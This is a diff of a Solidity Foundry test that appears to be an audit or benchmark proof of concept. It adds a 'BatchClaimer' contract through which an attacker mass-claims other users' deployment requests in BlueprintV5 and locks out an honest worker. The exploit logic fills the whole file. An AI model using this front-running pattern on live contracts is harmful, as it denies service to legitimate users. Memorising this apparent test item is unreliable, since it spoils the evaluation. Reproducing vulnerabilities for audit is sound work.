@@ -2,64 +2,75 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+
+contract BatchClaimer_108_L15_r1 {
+    BlueprintV5 public immutable blueprint;
+
+    constructor(BlueprintV5 _blueprint) {
+        blueprint = _blueprint;
+    }
+
+    function claimAll(bytes32[] calldata projectIds, bytes32[] calldata requestIds) external {
+        for (uint256 i = 0; i < projectIds.length; i++) {
+            blueprint.submitDeploymentRequest(projectIds[i], requestIds[i]);
+        }
+    }
+}
 
 contract Exploit_108_L15_r1 is ExhibitHarness {
+    function _createRequest(address user, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32 reqId)
+    {
+        vm.prank(user);
+        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://app.crestal.network");
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
-        _impact("cond_admin_action", 1);
 
-        address victim = address(0xB0B);
-        address attacker = address(0xBAD);
-        address legitWorker = address(0xC0FFEE);
+        bytes32 pid1 = bytes32(uint256(0x1001));
+        bytes32 pid2 = bytes32(uint256(0x1002));
+        bytes32 pid3 = bytes32(uint256(0x1003));
 
-        _victim(victim);
-        _attacker(attacker);
-        _protocol(address(blueprint));
+        bytes32 req1 = _createRequest(address(0xB0B1), pid1, "proposal-1");
+        bytes32 req2 = _createRequest(address(0xB0B2), pid2, "proposal-2");
+        bytes32 req3 = _createRequest(address(0xB0B3), pid3, "proposal-3");
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(victim, 1);
-        nft.mint(victim, 2);
+        address honestWorker = address(0xBEEF);
 
-        bytes32 projectA = keccak256("projectA");
-        bytes32 projectB = keccak256("projectB");
-        bytes32 reqA;
-        bytes32 reqB;
-
-        vm.startPrank(victim);
-        reqA = blueprint.createAgentWithNFT(projectA, "proposalA", address(0), "app.crestal.network", 2);
-        reqB = blueprint.createAgentWithNFT(projectB, "proposalB", address(0), "app.crestal.network", 1);
-        vm.stopPrank();
-
-        // Before attack: legitimate worker can claim a normal request.
-        vm.prank(legitWorker);
+        vm.prank(honestWorker);
         bool okBefore = _probe(
-            "submitDeploymentRequest",
+            "honestWorkerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
         );
-        assertTrue(okBefore, "legit worker could not claim before attack");
+        assertTrue(okBefore, "honest claim before attack failed");
 
-        // Attacker claims victim's request and withholds proof.
+        address attacker = address(0xA77AC);
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projectB, reqB);
+        BatchClaimer_108_L15_r1 claimer = new BatchClaimer_108_L15_r1(blueprint);
 
-        // Owner attempts mitigation through resetAgentCreationStatus.
-        blueprint.resetAgentCreationStatus(victim, 1);
+        bytes32[] memory pids = new bytes32[](2);
+        bytes32[] memory reqs = new bytes32[](2);
+        pids[0] = pid2;
+        pids[1] = pid3;
+        reqs[0] = req2;
+        reqs[1] = req3;
 
-        // Assignment remains bound to the attacker.
-        (, address boundWorker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(boundWorker, attacker, "worker assignment was revoked");
+        vm.prank(attacker);
+        claimer.claimAll(pids, reqs);
 
-        // After attack and owner mitigation, legitimate worker still cannot claim.
-        vm.prank(legitWorker);
+        (, address assignedWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(assignedWorker, address(claimer), "attacker contract did not claim request");
+
+        vm.prank(honestWorker);
         bool okAfter = _probe(
-            "submitDeploymentRequest",
+            "honestWorkerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
         );
-        assertFalse(okAfter, "operation still works after attack and owner mitigation");
+        assertFalse(okAfter, "honest claim after attack should revert");
     }
 }
